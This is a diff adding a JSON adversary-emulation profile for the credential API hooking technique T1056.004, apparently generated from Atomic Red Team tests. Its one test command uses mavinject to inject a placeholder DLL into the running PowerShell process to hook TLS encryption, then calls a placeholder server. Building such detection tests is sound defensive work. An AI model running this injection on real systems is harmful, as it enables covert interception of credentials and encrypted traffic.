@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1056_004",
+  "name": "T1056.004: Input Capture: Credential API Hooking",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1056.004.",
+  "technique_ids": [
+    "T1056.004"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1056.004",
+      "technique_name": "Input Capture: Credential API Hooking",
+      "name": "Hook PowerShell TLS Encrypt/Decrypt Messages",
+      "auto_generated_guid": "de1934ea-1fbf-425b-8795-65fb27dd7e33",
+      "executor": "powershell",
+      "command": "mavinject $pid /INJECTRUNNING \"#{file_name}\"\nInvoke-WebRequest #{server_name} -UseBasicParsing\n"
+    }
+  ]
+}
